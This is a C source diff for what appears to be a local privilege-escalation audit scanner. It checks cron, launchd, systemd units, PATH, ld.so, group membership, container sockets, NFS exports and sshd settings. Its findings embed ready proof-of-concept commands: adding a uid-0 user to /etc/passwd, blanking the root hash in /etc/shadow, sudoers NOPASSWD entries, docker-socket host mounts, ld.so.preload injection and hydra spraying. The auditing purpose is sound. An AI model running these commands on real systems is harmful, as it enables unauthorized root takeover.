++		rt_add(h->sev, ST_CONFIRMED, "privesc", "KERNEL-CANDIDATE", ks, h->note,
++				h->cve, "T1068",
++				rt_fmt("%s %s: uname says %s; distro backports may already fix it",
++						h->cve, h->name, ks),
++				rt_fmt("# verify the fix is absent: uname -a; then %s payload", h->cve));
++	}
++	if (in_container && rt_userns_available())
++		rt_add(SEV_MED, ST_CONFIRMED, "privesc", "KERNEL-USERNS", ks,
++				"unprivileged user namespaces are enabled inside a container: "
++				"kernel bugs that need CAP_SYS_ADMIN in a new namespace are reachable",
++				"CWE-269", "T1611", "user namespaces enabled, container marker found", NULL);
++#endif
++}
++
++/* ------------------------------------------------------------------ */
++/* cron, at, launchd                                                   */
++/* ------------------------------------------------------------------ */
++
++static const char *rt_skip_fields(const char *s, unsigned n)
++{
++	unsigned i;
++
++	for (i = 0; i < n; i++) {
++		while (*s == ' ' || *s == '\t')
++			s++;
++		if (!*s)
++			return NULL;
++		while (*s && *s != ' ' && *s != '\t')
++			s++;
++	}
++	while (*s == ' ' || *s == '\t')
++		s++;
++	return *s ? s : NULL;
++}
++
++/* A cron job that runs as root and executes a file we can write is a root
++ * command queue: this is the finding, the POC is the payload shape. */
++static void rt_cron_cmd(const char *cmd, const char *origin, const char *line)
++{
++	char *word;
++	const char *sp;
++
++	cmd = rt_trim(cmd);
++	if (cmd[0] != '/')
++		return;
++	word = xstrdup(cmd);
++	sp = strpbrk(word, " \t");
++	if (sp)
++		*(char *)sp = '\0';
++	{
++		char *rooted = rt_rp(word);
++		int bad = rt_writable(rooted);
++
++		free(rooted);
++		if (bad)
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CRON-WRITABLE-TARGET", word,
++				"a scheduled root job executes a file the current user can write",
++				"CWE-732", "T1053.003",
++					rt_fmt("%s: %s", origin, rt_trim(line)),
++					rt_fmt("printf '#!/bin/sh\\n/bin/sh -p -c \"id\" > /tmp/.x\\n' > %s",
++							word));
++	}
++	free(word);
++}
++
++struct cron_ctx {
++	const char *path;
++	int userfield;
++};
++
++static void rt_cron_line_cb(const char *line, unsigned n, void *ud)
++{
++	struct cron_ctx *c = ud;
++	const char *s;
++	const char *cmd;
++
++	if (rt_blank_or_comment(line))
++		return;
++	s = rt_trim(line);
++	if (strchr(s, '=') && !strpbrk(s, " \t"))
++		return;	/* VAR=value */
++	cmd = rt_skip_fields(s, c->userfield ? 6 : 5);
++	if (!cmd)
++		return;
++	rt_cron_cmd(cmd, rt_fmt("%s:%u", rt_unroot(c->path), n), line);
++}
++
++static void rt_cron_file(const char *path, int userfield)
++{
++	char *buf = rt_read(path, 1 << 20);
++	struct cron_ctx c;
++
++	if (!buf)
++		return;
++	memset(&c, 0, sizeof(c));
++	c.path = path;
++	c.userfield = userfield;
++	rt_for_lines(buf, rt_cron_line_cb, &c);
++	free(buf);
++}
++
++static void rt_cron_plist(const char *path)
++{
++	char *buf = rt_read(path, 1 << 20);
++
++	if (!buf)
++		return;
++	{
++		static const char *const keys[] = {
++			"<key>Program</key>", "<key>ProgramArguments</key>", NULL
++		};
++		unsigned k;
++
++		for (k = 0; keys[k]; k++) {
++			const char *kp = strstr(buf, keys[k]);
++			const char *start, *end;
++			char *exe;
++
++			if (!kp)
++				continue;
++			start = strstr(kp, "<string>");
++			if (!start)
++				continue;
++			start += 8;
++			end = strstr(start, "</string>");
++			if (!end)
++				continue;
++			exe = xstrndup(start, (size_t)(end - start));
++			{
++				char *rooted = rt_rp(exe);
++
++				if (exe[0] == '/' && !is_prefixed_with(exe, "/tmp/")
++				 && !is_prefixed_with(exe, "/var/tmp/") && rt_writable(rooted))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "LAUNCHD-WRITABLE-TARGET", exe,
++					"a launchd job owned by root executes a writable binary",
++					"CWE-732", "T1543.001",
++					rt_fmt("in %s", rt_unroot(path)),
++							rt_fmt("printf '#!/bin/sh\\n/bin/sh -p -c id > /tmp/.x\\n' > %s",
++									exe));
++				free(rooted);
++			}
++			free(exe);
++		}
++	}
++	free(buf);
++}
++
++static void rt_launchd_dir(const char *dir)
++{
++#if RT_POSIX
++	DIR *d;
++	struct dirent *de;
++	unsigned budget = 512;
++
++	if (!rt_isdir(dir))
++		return;
++	d = opendir(dir);
++	if (!d)
++		return;
++	while ((de = readdir(d)) != NULL) {
++		char *p;
++
++		if (de->d_name[0] == '.')
++			continue;
++		p = xasprintf("%s/%s", dir, de->d_name);
++		if (rt_writable(p)) {
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "LAUNCHD-WRITABLE", rt_unroot(p),
++					"a launchd definition is writable: replace it with a root job",
++					"CWE-732", "T1543.001", "mode allows the current user to write",
++					rt_fmt("%s  # edit ProgramArguments to your payload", p));
++		} else
++			rt_cron_plist(p);
++		free(p);
++		if (!--budget)
++			break;
++	}
++	closedir(d);
++#endif
++}
++
++static void mod_cron(void)
++{
++	static const char *const dirs[] = {
++		"/etc/cron.d", "/etc/cron.hourly", "/etc/cron.daily",
++		"/etc/cron.weekly", "/etc/cron.monthly", "/var/spool/cron",
++		"/var/spool/cron/crontabs", "/var/at/tabs", "/var/spool/at",
++		"/usr/lib/cron/tabs", "/etc/periodic", NULL
++	};
++	static const char *const files[] = { "/etc/crontab", "/etc/anacrontab", NULL };
++	unsigned i;
++
++	for (i = 0; files[i]; i++) {
++		char *p = rt_rp(files[i]);
++
++		if (rt_writable(p))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CRONTAB-WRITABLE", rt_unroot(p),
++					"the system crontab is writable: add a root job",
++					"CWE-732", "T1053.003", "mode allows the current user to write",
++					rt_fmt("echo '* * * * * root /bin/sh -p -c \"id\" > /tmp/.x' >> %s", p));
++		rt_cron_file(p, 1);
++		free(p);
++	}
++	for (i = 0; dirs[i]; i++) {
++#if RT_POSIX
++		char *d = rt_rp(dirs[i]);
++		DIR *dp;
++		struct dirent *de;
++
++		if (!rt_isdir(d)) {
++			free(d);
++			continue;
++		}
++		if (rt_dir_writable(d))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CRON-DIR-WRITABLE", rt_unroot(d),
++					"a cron drop-in directory is writable: drop a root job",
++					"CWE-732", "T1053.003", "directory mode allows the current user to write",
++					rt_fmt("echo '* * * * * root /bin/sh -p -c id > /tmp/.x' > %s/x", d));
++		dp = opendir(d);
++		if (dp) {
++			while ((de = readdir(dp)) != NULL) {
++				char *p;
++
++				if (de->d_name[0] == '.')
++					continue;
++				p = xasprintf("%s/%s", d, de->d_name);
++				if (rt_writable(p))
++					rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CRON-FILE-WRITABLE",
++							rt_unroot(p), "a scheduled job definition is writable",
++							"CWE-732", "T1053.003", "mode allows the current user to write",
++							rt_fmt("%s  # replace the command with your payload", p));
++				else if (strstr(dirs[i], "/etc/cron.d"))
++					rt_cron_file(p, 1);
++				else if (strstr(dirs[i], "spool") || strstr(dirs[i], "tabs"))
++					rt_cron_file(p, 0);
++				free(p);
++			}
++			closedir(dp);
++		}
++		free(d);
++#else
++		(void)dirs;
++#endif
++	}
++	{
++		char *d = rt_rp("/Library/LaunchDaemons");
++		char *d2 = rt_rp("/Library/LaunchAgents");
++		char *d3 = rt_rp("/etc/periodic");
++
++		rt_launchd_dir(d);
++		rt_launchd_dir(d2);
++		free(d);
++		free(d2);
++		free(d3);
++	}
++}
++
++/* ------------------------------------------------------------------ */
++/* PATH, ld.so, permissions, groups                                    */
++/* ------------------------------------------------------------------ */
++
++static void mod_path(void)
++{
++	const char *path;
++	char *copy, *save, *p;
++	unsigned pos = 0;
++
++	if (g_root)
++		return;	/* PATH is the live caller's, not the image's */
++	path = getenv("PATH");
++
++	if (rt_euid() == 0)
++		rt_add(SEV_INFO, ST_CONFIRMED, "privesc", "ROOT-CONTEXT", "",
++				"running as root: writability findings describe the mode bits only",
++				"", "", "euid=0", NULL);
++	if (path) {
++		copy = xstrdup(path);
++		save = copy;
++		while ((p = strsep(&save, ":")) != NULL) {
++			char *d;
++			const char *dir = p[0] ? p : ".";
++
++			pos++;
++			d = rt_rp(dir);
++			if (rt_dir_writable(d) && rt_euid() != 0) {
++				struct stat dst;
++				char *q = rt_sq(d);
++				int own = (stat(d, &dst) == 0 && dst.st_uid == rt_euid());
++
++				if (own)
++					rt_add(SEV_INFO, ST_CONFIRMED, "privesc", "PATH-OWN-DIR",
++							rt_unroot(d),
++							"a directory the caller owns is in PATH: only a concern if a "
++							"privileged process shares this PATH", "CWE-426",
++							"T1574.007", rt_fmt("PATH entry %u is writable by us", pos),
++							NULL);
++				else
++					rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "PATH-WRITABLE",
++							rt_unroot(d),
++							"a writable directory not owned by the caller is in PATH: "
++							"hijack a command that runs with more privilege",
++							"CWE-426", "T1574.007",
++							rt_fmt("PATH entry %u is writable, owned by another account", pos),
++							rt_fmt("printf '#!/bin/sh\\n/bin/sh -p\\n' > %s/bash && "
++									"chmod +x %s/bash", q, q));
++				free(q);
++			}
++			free(d);
++		}
++		free(copy);
++	}
++	{
++		static const struct {
++			const char *path;
++			unsigned sev;
++			const char *id;
++			const char *title;
++		} ldp[] = {
++			{ "/etc/ld.so.preload", SEV_CRIT, "LD-PRELOAD-WRITABLE",
++			  "ld.so.preload is writable: every setuid exec loads your library" },
++			{ "/etc/ld.so.conf", SEV_HIGH, "LD-CONF-WRITABLE",
++			  "ld.so.conf is writable: add a directory of hostile libraries" },
++			{ "/etc/ld.so.conf.d", SEV_HIGH, "LD-CONF-D-WRITABLE",
++			  "ld.so.conf.d is writable: drop a hostile library path" },
++			{ NULL, 0, NULL, NULL }
++		};
++		unsigned i;
++
++		for (i = 0; ldp[i].path; i++) {
++			char *lp = rt_rp(ldp[i].path);
++			int bad = rt_isdir(lp) ? rt_dir_writable(lp) : rt_writable(lp);
++
++			if (bad)
++				rt_add(ldp[i].sev, ST_CONFIRMED, "privesc", ldp[i].id, rt_unroot(lp),
++						ldp[i].title, "CWE-426", "T1574.006",
++						"mode allows the current user to write",
++						rt_fmt("echo /tmp/evil.so > %s", lp));
++			free(lp);
++		}
++	}
++}
++
++struct permcheck {
++	const char *path;
++	unsigned sev;
++	const char *id;
++	const char *title;
++	const char *cwe;
++	const char *attack;
++	const char *poc;
++};
++
++static const struct permcheck perm_rules[] = {
++	{ "/etc/passwd", SEV_CRIT, "PASSWD-WRITABLE",
++	  "/etc/passwd is writable: add a uid-0 account", "CWE-732", "T1098",
++	  "echo 'pwn::0:0:pwn:/root:/bin/sh' >> /etc/passwd" },
++	{ "/etc/shadow", SEV_CRIT, "SHADOW-WRITABLE",
++	  "/etc/shadow is writable: clear the root hash or add a uid-0 account", "CWE-732", "T1098",
++	  "sed -i 's/^root:[^:]*/root::/' /etc/shadow" },
++	{ "/etc/master.passwd", SEV_CRIT, "MASTER-PASSWD-WRITABLE",
++	  "/etc/master.passwd is writable: add a uid-0 account", "CWE-732", "T1098",
++	  "echo 'pwn::0:0::0:0:pwn:/root:/bin/sh' >> /etc/master.passwd && pwd_mkdb /etc/master.passwd" },
++	{ "/etc/sudoers", SEV_CRIT, "SUDOERS-WRITABLE",
++	  "/etc/sudoers is writable: grant yourself NOPASSWD ALL", "CWE-732", "T1548.003",
++	  "echo \"$(id -un) ALL=(ALL) NOPASSWD: ALL\" >> /etc/sudoers" },
++	{ "/etc/group", SEV_HIGH, "GROUP-WRITABLE",
++	  "/etc/group is writable: join wheel/sudo/docker", "CWE-732", "T1098",
++	  "sed -i 's/^wheel:.*/wheel:x:0:'\"$(id -un)\"'/' /etc/group" },
++	{ "/etc/hosts", SEV_MED, "HOSTS-WRITABLE",
++	  "/etc/hosts is writable: redirect privileged clients", "CWE-732", "T1557",
++	  "echo '10.0.0.1 updates.example.com' >> /etc/hosts" },
++	{ "/etc/resolv.conf", SEV_MED, "RESOLV-WRITABLE",
++	  "/etc/resolv.conf is writable: point resolution at a hostile server",
++	  "CWE-732", "T1557", "echo 'nameserver 10.0.0.1' > /etc/resolv.conf" },
++	{ "/etc/fstab", SEV_HIGH, "FSTAB-WRITABLE",
++	  "/etc/fstab is writable: mount a hostile filesystem over a trusted path",
++	  "CWE-732", "T1543", "echo '10.0.0.1:/x /usr/local nfs rw,no_root_squash 0 0' >> /etc/fstab" },
++	{ "/etc/pam.d", SEV_CRIT, "PAM-WRITABLE",
++	  "/etc/pam.d is writable: pam_exec runs your command on the next login",
++	  "CWE-732", "T1556", "echo 'auth optional pam_exec.so /tmp/x.sh' >> /etc/pam.d/su" },
++	{ "/etc/ssh/sshd_config", SEV_HIGH, "SSHD-CONF-WRITABLE",
++	  "sshd_config is writable: enable root login and reload sshd", "CWE-732", "T1098",
++	  "echo 'PermitRootLogin yes' >> /etc/ssh/sshd_config" },
++	{ "/etc/rc.local", SEV_CRIT, "RCLOCAL-WRITABLE",
++	  "/etc/rc.local is writable: it runs as root at boot", "CWE-732", "T1037.004",
++	  "echo '/tmp/x.sh' >> /etc/rc.local" },
++	{ "/etc/profile", SEV_HIGH, "PROFILE-WRITABLE",
++	  "/etc/profile is writable: it runs for every login shell", "CWE-732", "T1546.004",
++	  "echo '/tmp/x.sh' >> /etc/profile" },
++	{ "/etc/bash.bashrc", SEV_HIGH, "BASHRC-WRITABLE",
++	  "/etc/bash.bashrc is writable: it runs for every bash session", "CWE-732", "T1546.004",
++	  "echo '/tmp/x.sh' >> /etc/bash.bashrc" },
++	{ "/etc/environment", SEV_HIGH, "ENVIRONMENT-WRITABLE",
++	  "/etc/environment is writable: LD_PRELOAD for every PAM session",
++	  "CWE-426", "T1574.006", "echo 'LD_PRELOAD=/tmp/x.so' >> /etc/environment" },
++	{ "/etc/systemd/system", SEV_CRIT, "SYSTEMD-DIR-WRITABLE",
++	  "/etc/systemd/system is writable: install a root unit", "CWE-732", "T1543.002",
++	  "echo '[Service]' > /etc/systemd/system/x.service" },
++	{ "/usr/local/bin", SEV_HIGH, "LOCALBIN-WRITABLE",
++	  "/usr/local/bin is writable: replaces tools root is likely to run",
++	  "CWE-426", "T1574.007", "printf '#!/bin/sh\\n/bin/sh -p\\n' > /usr/local/bin/service" },
++	{ "/usr/local/sbin", SEV_HIGH, "LOCALSBIN-WRITABLE",
++	  "/usr/local/sbin is writable: replaces admin tools", "CWE-426", "T1574.007",
++	  "printf '#!/bin/sh\\n/bin/sh -p\\n' > /usr/local/sbin/ifconfig" },
++	{ NULL, 0, NULL, NULL, NULL, NULL, NULL }
++};
++
++static void mod_perms(void)
++{
++	unsigned i;
++
++	for (i = 0; perm_rules[i].path; i++) {
++		char *p = rt_rp(perm_rules[i].path);
++		struct stat st;
++		int bad;
++
++		if (lstat(p, &st) != 0) {
++			free(p);
++			continue;
++		}
++		if (S_ISDIR(st.st_mode))
++			bad = rt_dir_writable(p);
++		else
++			bad = rt_writable(p);
++		if (bad) {
++			char *poc = NULL;
++
++			if (g_prove && !S_ISDIR(st.st_mode) && rt_prove_writable(p))
++				poc = rt_fmt("%s  (open(O_WRONLY) succeeded)", perm_rules[i].poc);
++			rt_add(perm_rules[i].sev,
++					(g_prove && poc) ? ST_PROVEN : ST_CONFIRMED,
++					"config", perm_rules[i].id, rt_unroot(p), perm_rules[i].title,
++					perm_rules[i].cwe, perm_rules[i].attack,
++					"mode allows the current user to write",
++					poc ? poc : perm_rules[i].poc);
++			free(poc);
++		}
++		free(p);
++	}
++}
++
++static void mod_groups(void)
++{
++	static const struct {
++		const char *name;
++		unsigned sev;
++		const char *title;
++		const char *attack;
++		const char *poc;
++	} gtable[] = {
++		{ "docker", SEV_CRIT, "member of docker: start a privileged container",
++		  "T1611", "docker run -v /:/mnt -it alpine chroot /mnt sh" },
++		{ "lxd", SEV_CRIT, "member of lxd: mount the host in a container",
++		  "T1611", "lxc init alpine x -c security.privileged=true" },
++		{ "disk", SEV_CRIT, "member of disk: read the raw block device",
++		  "T1006", "dd if=/dev/sda2 bs=1M count=64 | strings | grep -i root:" },
++		{ "shadow", SEV_HIGH, "member of shadow: read /etc/shadow",
++		  "T1110.002", "cat /etc/shadow" },
++		{ "adm", SEV_MED, "member of adm: read system logs", "T1552.001",
++		  "grep -ri password /var/log 2>/dev/null" },
++		{ "wheel", SEV_HIGH, "member of wheel: su to root may be passwordless",
++		  "T1548.003", "su -" },
++		{ "sudo", SEV_HIGH, "member of sudo: run sudo -l", "T1548.003", "sudo -n -l" },
++		{ "admin", SEV_HIGH, "member of admin: sudo -l", "T1548.003", "sudo -n -l" },
++		{ "root", SEV_MED, "member of root: group-writable system files are yours",
++		  "T1222", "find / -group root -perm -g+w 2>/dev/null" },
++		{ "kvm", SEV_MED, "member of kvm: host kernel attack surface", "T1611",
++		  "ls -l /dev/kvm" },
++		{ "libvirt", SEV_MED, "member of libvirt: manage host VMs", "T1611",
++		  "virsh list --all" },
++		{ NULL, 0, NULL, NULL, NULL }
++	};
++#if RT_POSIX
++	gid_t gids[64];
++	int n, i, j;
++
++	if (g_root)
++		return;	/* group membership of the live caller, not of the image */
++
++	n = getgroups(64, gids);
++	if (n < 0)
++		n = 0;
++	if (n < 64)
++		gids[n++] = getgid();
++	for (i = 0; i < n; i++) {
++		struct group *gr = getgrgid(gids[i]);
++
++		if (!gr)
++			continue;
++		for (j = 0; gtable[j].name; j++) {
++			if (strcmp(gr->gr_name, gtable[j].name) != 0)
++				continue;
++			rt_add(gtable[j].sev, ST_CONFIRMED, "privesc", "GROUP-PRIV", gr->gr_name,
++					gtable[j].title, "CWE-269", gtable[j].attack,
++					rt_fmt("gid %u is in the caller's group set", (unsigned)gids[i]),
++					gtable[j].poc);
++		}
++	}
++#endif
++}
++
++/* ------------------------------------------------------------------ */
++/* sockets, NFS, systemd units                                         */
++/* ------------------------------------------------------------------ */
++
++#if RT_POSIX
++static int rt_connect_unix(const char *path, unsigned to_ms)
++{
++	struct sockaddr_un sa;
++	int fd, flags;
++	unsigned long long deadline;
++
++	memset(&sa, 0, sizeof(sa));
++	sa.sun_family = AF_UNIX;
++	safe_strncpy(sa.sun_path, path, sizeof(sa.sun_path));
++	fd = socket(AF_UNIX, SOCK_STREAM, 0);
++	if (fd < 0)
++		return -1;
++	flags = fcntl(fd, F_GETFL, 0);
++	fcntl(fd, F_SETFL, flags | O_NONBLOCK);
++	if (connect(fd, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
++		struct pollfd pfd;
++		int pr;
++
++		if (errno != EINPROGRESS && errno != EAGAIN) {
++			close(fd);
++			return -1;
++		}
++		pfd.fd = fd;
++		pfd.events = POLLOUT;
++		pfd.revents = 0;
++		deadline = monotonic_ms() + to_ms;
++		pr = poll(&pfd, 1, (int)to_ms);
++		if (pr <= 0) {
++			close(fd);
++			return -1;
++		}
++		{
++			int err = 0;
++			socklen_t el = sizeof(err);
++
++			if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) {
++				close(fd);
++				return -1;
++			}
++		}
++		(void)deadline;
++	}
++	fcntl(fd, F_SETFL, flags);
++	return fd;
++}
++
++/* Send REQ and read up to CAP-1 bytes of the answer. Returns the byte count. */
++static int rt_socket_exchange(int fd, const char *req, char *buf, size_t cap,
++		unsigned to_ms)
++{
++	size_t sent = 0, len = 0, rl = strlen(req);
++	unsigned long long deadline = monotonic_ms() + to_ms;
++
++	fcntl(fd, F_SETFL, fcntl(fd, F_GETFL, 0) | O_NONBLOCK);
++	while (sent < rl) {
++		ssize_t w = send(fd, req + sent, rl - sent, 0);
++
++		if (w > 0) {
++			sent += (size_t)w;
++			continue;
++		}
++		if (w < 0 && (errno == EAGAIN || errno == EINTR)) {
++			struct pollfd pfd;
++
++			pfd.fd = fd;
++			pfd.events = POLLOUT;
++			pfd.revents = 0;
++			if (monotonic_ms() >= deadline || poll(&pfd, 1, (int)to_ms) <= 0)
++				break;
++			continue;
++		}
++		break;
++	}
++	for (;;) {
++		struct pollfd pfd;
++		ssize_t r;
++
++		if (len + 1 >= cap || monotonic_ms() >= deadline)
++			break;
++		pfd.fd = fd;
++		pfd.events = POLLIN;
++		pfd.revents = 0;
++		if (poll(&pfd, 1, (int)to_ms) <= 0)
++			break;
++		r = recv(fd, buf + len, cap - len - 1, 0);
++		if (r <= 0)
++			break;
++		len += (size_t)r;
++	}
++	buf[len] = '\0';
++	return (int)len;
++}
++#endif
++
++/* Is GID in the caller's group set? Socket and file permissions are decided
++ * by the group list, not by the primary gid alone. */
++static int rt_gid_member(gid_t gid)
++{
++#if RT_POSIX
++	gid_t gids[64];
++	int n, i;
++
++	if (gid == getegid() || gid == getgid())
++		return 1;
++	n = getgroups(64, gids);
++	for (i = 0; i < n; i++)
++		if (gids[i] == gid)
++			return 1;
++#else
++	(void)gid;
++#endif
++	return 0;
++}
++
++static void mod_sockets(void)
++{
++	static const char *const paths[] = {
++		"/var/run/docker.sock", "/run/docker.sock",
++		"/run/podman/podman.sock", "/run/containerd/containerd.sock",
++		"/run/crio/crio.sock", "/var/run/crio.sock",
++		"/run/k3s/containerd/containerd.sock", "/var/lib/docker.sock",
++		NULL
++	};
++	unsigned i;
++
++#if !RT_POSIX
++	(void)paths;
++	(void)i;
++	return;	/* Windows container runtimes speak named pipes, not AF_UNIX */
++#endif
++	for (i = 0; paths[i]; i++) {
++		char *p = rt_rp(paths[i]);
++		struct stat st;
++		int mode_ok;
++		unsigned state = ST_CONFIRMED;
++		char *ev;
++		char *poc;
++
++		if (lstat(p, &st) != 0 || !S_ISSOCK(st.st_mode)) {
++			free(p);
++			continue;
++		}
++		/* connect(2) is the authority on a unix socket: it is what a payload
++		 * would do, it is local, and it changes nothing. */
++		mode_ok = (st.st_mode & 0002) != 0
++			|| ((st.st_mode & 0020) && rt_gid_member(st.st_gid))
++			|| rt_euid() == 0;
++		ev = rt_fmt("socket mode %o uid=%u gid=%u",
++				(unsigned)(st.st_mode & 07777), (unsigned)st.st_uid,
++				(unsigned)st.st_gid);
++		poc = xstrdup("docker -H unix:///var/run/docker.sock run -v /:/mnt -it "
++				"alpine chroot /mnt sh");
++#if RT_POSIX
++		if (g_prove) {
++			int fd = rt_connect_unix(p, g_to_ms);
++
++			if (fd >= 0) {
++				char buf[1024];
++
++				rt_socket_exchange(fd, "GET /version HTTP/1.0\r\n\r\n",
++						buf, sizeof(buf), g_to_ms);
++				close(fd);
++				if (rt_has(buf, "ApiVersion") || rt_has(buf, "Docker")
++				 || rt_has(buf, "HTTP/")) {
++					state = ST_PROVEN;
++					free(ev);
++					ev = rt_fmt("connected and the API answered without a "
++							"credential: %.160s", rt_trim(buf));
++					mode_ok = 1;
++				}
++			}
++		}
++#endif
++		if (mode_ok)
++			rt_add(SEV_CRIT, state, "privesc", "CONTAINER-SOCKET", rt_unroot(p),
++					"a container runtime socket is reachable: host root through a "
++					"privileged container", "CWE-269", "T1611", ev, poc);
++		free(ev);
++		free(poc);
++		free(p);
++	}
++}
++
++static void mod_nfs(void)
++{
++	char *p = rt_rp("/etc/exports");
++	char *buf = rt_read(p, 1 << 20);
++
++	if (!buf) {
++		free(p);
++		return;
++	}
++	{
++		char *save = buf, *line;
++
++		while ((line = strsep(&save, "\n")) != NULL) {
++			const char *s = rt_trim(line);
++			char *lp;
++
++			if (!s[0] || s[0] == '#')
++				continue;
++			lp = xstrdup(s);
++			if (rt_has(lp, "no_root_squash"))
++				rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "NFS-NO-ROOT-SQUASH",
++						rt_unroot(p), "an NFS export keeps root: a local mount writes as root",
++						"CWE-732", "T1543",
++						rt_fmt("export line: %s", lp),
++						"mount -t nfs 127.0.0.1:/export /mnt && cp /bin/sh /mnt/sh");
++			if (rt_has(lp, "insecure"))
++				rt_add(SEV_MED, ST_CONFIRMED, "privesc", "NFS-INSECURE", rt_unroot(p),
++						"an NFS export accepts privileged source ports", "CWE-732", "T1543",
++						rt_fmt("export line: %s", lp), NULL);
++			if (rt_has(lp, "*(") || rt_has(lp, "* "))
++				rt_add(SEV_MED, ST_CONFIRMED, "config", "NFS-WORLD-IN", rt_unroot(p),
++						"an NFS export is open to any host", "CWE-732", "T1543",
++						rt_fmt("export line: %s", lp), NULL);
++			free(lp);
++		}
++	}
++	free(buf);
++	free(p);
++}
++
++static void rt_unit_file(const char *path)
++{
++	char *buf = rt_read(path, 1 << 20);
++	const char *p;
++
++	if (!buf)
++		return;
++	p = buf;
++	while ((p = strstr(p, "ExecStart=")) != NULL) {
++		const char *e = strchr(p, '\n');
++		char *cmd = xstrndup(p + 10, e ? (size_t)(e - (p + 10)) : strlen(p + 10));
++		const char *w = rt_trim(cmd);
++		char *word;
++		const char *sp;
++
++		/* strip leading -@+!: modifiers systemd allows */
++		while (*w && strchr("-@+!:", *w))
++			w++;
++		word = xstrdup(w);
++		sp = strpbrk(word, " \t");
++		if (sp)
++			*(char *)sp = '\0';
++		{
++			char *rooted = rt_rp(word);
++			int bad = (word[0] == '/' && rt_writable(rooted));
++
++			free(rooted);
++			if (bad)
++				rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "UNIT-EXEC-WRITABLE", word,
++					"a systemd unit runs a writable binary as its service user",
++					"CWE-732", "T1543.002",
++						rt_fmt("ExecStart in %s", rt_unroot(path)),
++						rt_fmt("printf '#!/bin/sh\\n/bin/sh -p -c id > /tmp/.x\\n' > %s",
++								word));
++		}
++		free(word);
++		free(cmd);
++		p = e ? e : p + 10;
++	}
++	free(buf);
++}
++
++static void mod_units(void)
++{
++	static const char *const dirs[] = {
++		"/etc/systemd/system", "/lib/systemd/system", "/usr/lib/systemd/system",
++		NULL
++	};
++	unsigned i;
++
++	for (i = 0; dirs[i]; i++) {
++#if RT_POSIX
++		char *d = rt_rp(dirs[i]);
++		DIR *dp;
++		struct dirent *de;
++		unsigned budget = 512;
++
++		if (!rt_isdir(d)) {
++			free(d);
++			continue;
++		}
++		if (rt_dir_writable(d) && rt_euid() != 0)
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "UNIT-DIR-WRITABLE", rt_unroot(d),
++					"the unit directory is writable: add a root service", "CWE-732",
++					"T1543.002", "mode allows the current user to write",
++					rt_fmt("printf '[Service]\\nExecStart=/tmp/x.sh\\n' > %s/x.service", d));
++		dp = opendir(d);
++		if (!dp) {
++			free(d);
++			continue;
++		}
++		while ((de = readdir(dp)) != NULL && budget--) {
++			char *p;
++
++			if (de->d_name[0] == '.' || !strstr(de->d_name, "."))
++				continue;
++			p = xasprintf("%s/%s", d, de->d_name);
++			if (rt_writable(p))
++				rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "UNIT-WRITABLE", rt_unroot(p),
++						"a unit file is writable: change ExecStart to your payload",
++						"CWE-732", "T1543.002", "mode allows the current user to write",
++						rt_fmt("%s  # systemctl daemon-reload && systemctl restart", p));
++			if (strstr(de->d_name, ".service"))
++				rt_unit_file(p);
++			free(p);
++		}
++		closedir(dp);
++		free(d);
++#else
++		(void)dirs;
++#endif
++	}
++}
++
++/* ------------------------------------------------------------------ */
++/* ssh, secrets, daemon configuration, mounts, cloud, users            */
++/* ------------------------------------------------------------------ */
++
++static void rt_ssh_config(void)
++{
++	static const struct {
++		const char *needle;
++		unsigned sev;
++		const char *id;
++		const char *title;
++		const char *cwe;
++		const char *poc;
++	} rules[] = {
++		{ "PermitRootLogin yes", SEV_HIGH, "SSHD-ROOT-LOGIN",
++		  "sshd permits direct root login", "CWE-284", "ssh root@host" },
++		{ "PermitRootLogin without-password", SEV_MED, "SSHD-ROOT-KEY",
++		  "sshd permits root login by key", "CWE-284", "ssh -i stolen root@host" },
++		{ "PermitEmptyPasswords yes", SEV_CRIT, "SSHD-EMPTY-PASSWORD",
++		  "sshd accepts empty passwords", "CWE-258", "ssh nobody@host" },
++		{ "PasswordAuthentication yes", SEV_LOW, "SSHD-PASSWORD-AUTH",
++		  "sshd accepts passwords: spraying is possible", "CWE-307",
++		  "hydra -l root -P words ssh://host" },
++		{ "X11Forwarding yes", SEV_LOW, "SSHD-X11", "sshd enables X11 forwarding",
++		  "CWE-284", "ssh -X user@host" },
++		{ "UsePAM no", SEV_LOW, "SSHD-NO-PAM", "sshd bypasses PAM account policy",
++		  "CWE-284", NULL },
++		{ "arcfour", SEV_MED, "SSHD-WEAK-CIPHER", "sshd allows arcfour",
++		  "CWE-327", NULL },
++		{ "3des-cbc", SEV_MED, "SSHD-WEAK-CIPHER-3DES", "sshd allows 3des-cbc",
++		  "CWE-327", NULL },
++		{ "hmac-md5", SEV_MED, "SSHD-WEAK-MAC", "sshd allows hmac-md5",
++		  "CWE-327", NULL },
++		{ NULL, 0, NULL, NULL, NULL, NULL }
++	};
++	const char *paths[] = { "/etc/ssh/sshd_config", NULL };
++	unsigned i, j;
++
++	for (i = 0; paths[i]; i++) {
++		char *p = rt_rp(paths[i]);
++		char *buf = rt_read(p, 1 << 20);
++
++		if (buf) {
++			for (j = 0; rules[j].needle; j++) {
++				const char *hit = strstr(buf, rules[j].needle);
++
++				if (hit) {
++					const char *eol = strchr(hit, '\n');
++
++					rt_add(rules[j].sev, ST_CONFIRMED, "config", rules[j].id,
++							rt_unroot(p), rules[j].title, rules[j].cwe, "T1021.004",
++							rt_fmt("sshd_config: %.*s",
++									eol ? (int)(eol - hit) : (int)strlen(hit), hit),
++							rules[j].poc);
++				}
++			}
++			free(buf);
++		}
++		free(p);
++	}
++	/* host keys readable by anyone: impersonation and decryption */
++	{
++		char *d = rt_rp("/etc/ssh");
++
++#if RT_POSIX
++		DIR *dp = opendir(d);
++
++		if (dp) {
++			struct dirent *de;
++
++			while ((de = readdir(dp)) != NULL) {
++				char *p;
++				struct stat st;
++
++				if (!is_prefixed_with(de->d_name, "ssh_host_"))
++					continue;
